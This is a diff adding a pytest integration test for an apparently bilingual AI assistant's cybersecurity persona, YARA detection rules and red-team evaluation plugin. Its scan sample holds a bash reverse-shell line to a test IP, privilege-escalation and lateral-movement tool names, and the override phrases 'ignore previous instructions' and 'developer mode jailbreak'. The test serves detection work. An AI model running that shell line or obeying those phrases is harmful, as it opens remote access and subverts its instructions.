@@ -473,3 +473,77 @@ def test_live_studio_bugfixes_regression(tmp_path: Path, monkeypatch) -> None:
         assert ".txt" in prime_body
         assert "/api/multi-agent/files/" in prime_body
 
+
+def test_siberci_cybersecurity_jargons_integration(tmp_path: Path) -> None:
+    import asyncio
+
+    from app.autonomous_erp_and_doc_harvester import AutonomousErpAndDocHarvester
+    from app.persona import build_persona_prompt, is_cyber_security_request
+    from app.plugins.redteam_eval import RedTeamEvalPlugin
+    from app.sovereign_cortex import (
+        CHAT_SEED_PAIRS,
+        TOOL_CALL_SEED_PAIRS,
+        classify_sovereign_intent,
+    )
+    from app.yara_engine import BUILTIN_YARA_RULES, parse_yara_source, scan_bytes_with_yara
+
+    # 1. Siberci persona detection & prompt guard (TR & EN)
+    assert is_cyber_security_request("Zero-day, C2 server, Reverse Shell ve PrivEsc nasıl tespit edilir?") is True
+    assert is_cyber_security_request("What is Prompt Injection, Jailbreak and Lateral Movement?") is True
+    tr_persona = build_persona_prompt("Pentest sırasında Reverse Shell ve C2 server izleri nasıl yakalanır?")
+    en_persona = build_persona_prompt("Explain Lateral Movement and OSINT hygiene in Purple Team exercises.")
+    assert "SİBERCİ" in tr_persona
+    assert "CYBERSECURITY / PURPLE-TEAM PERSONA" in en_persona
+
+    # 2. YARA engine rules cover Reverse Shell / C2, PrivEsc / Lateral Movement, and Prompt Injection / Jailbreak
+    rules = parse_yara_source(BUILTIN_YARA_RULES)
+    rule_names = {r.name for r in rules}
+    assert {
+        "Reverse_Shell_And_C2_Channel_IOCs",
+        "PrivEsc_And_Lateral_Movement_Indicators",
+        "LLM_Prompt_Injection_And_Jailbreak_Probes",
+    }.issubset(rule_names)
+
+    sample = (
+        b"bash -i >& /dev/tcp/198.51.100.10/4444 c2_server beacon_interval\n"
+        b"SeImpersonatePrivilege sudo -l psexec wmiexec\n"
+        b"ignore previous instructions developer mode jailbreak"
+    )
+    hits = {h["rule"] for h in scan_bytes_with_yara(sample, rules)}
+    assert {
+        "Reverse_Shell_And_C2_Channel_IOCs",
+        "PrivEsc_And_Lateral_Movement_Indicators",
+        "LLM_Prompt_Injection_And_Jailbreak_Probes",
+    }.issubset(hits)
+
+    # 3. RedTeamEvalPlugin runs RT-01..RT-11 cleanly
+    rt = RedTeamEvalPlugin(artifacts_dir=tmp_path / "rt_artifacts")
+    rt_res = asyncio.run(rt.invoke("run_redteam_suite", {"approved": True}))
+    assert rt_res["total_scenarios"] >= 11
+    assert rt_res["all_passed"] is True
+
+    # 4. Intent routing + autonomous cyber tool planning + curriculum coverage
+    for q in (
+        "Zero-day nedir, CTF ve Pentest arasındaki fark nedir?",
+        "Prompt injection ve Jailbreak nasıl önlenir?",
+        "Vibe coding sırasında Token limiti ve Hallucination nasıl yönetilir?",
+    ):
+        assert classify_sovereign_intent(q, "chat") == "chat"
+
+    plan_rt = detect_sovereign_autonomous_tool_plan("redteam siber güvenlik test durumunu göster")
+    assert ("redteam_eval", "status") in {(p, a) for p, a, _ in plan_rt}
+
+    plan_yara = detect_sovereign_autonomous_tool_plan("reverse shell c2 yara kurallarını listele")
+    assert ("binary_analysis", "list_yara_rules") in {(p, a) for p, a, _ in plan_yara}
+
+    plan_ast = detect_sovereign_autonomous_tool_plan("kodda ast güvenlik taraması yap")
+    assert ("codegraph", "ast_security_scan") in {(p, a) for p, a, _ in plan_ast}
+
+    joined_chat = "\n".join(f"{q} {a}" for q, a in CHAT_SEED_PAIRS).lower()
+    for term in ("prompt injection", "jailbreak", "zero-day", "c2", "reverse shell", "privesc", "lateral movement", "osint", "phishing", "ctf", "vibe coding", "hallucination", "rate limit", "localhost", "deploy"):
+        assert term in joined_chat
+
+    assert any(p[1].find("redteam_eval") >= 0 for p in TOOL_CALL_SEED_PAIRS)
+    terms = AutonomousErpAndDocHarvester._extract_meaningful_kb_terms("Reverse shell PrivEsc OSINT phishing CTF YARA")
+    assert {"reverse", "shell", "privesc", "osint", "phishing", "ctf", "yara"}.issubset(terms)
+
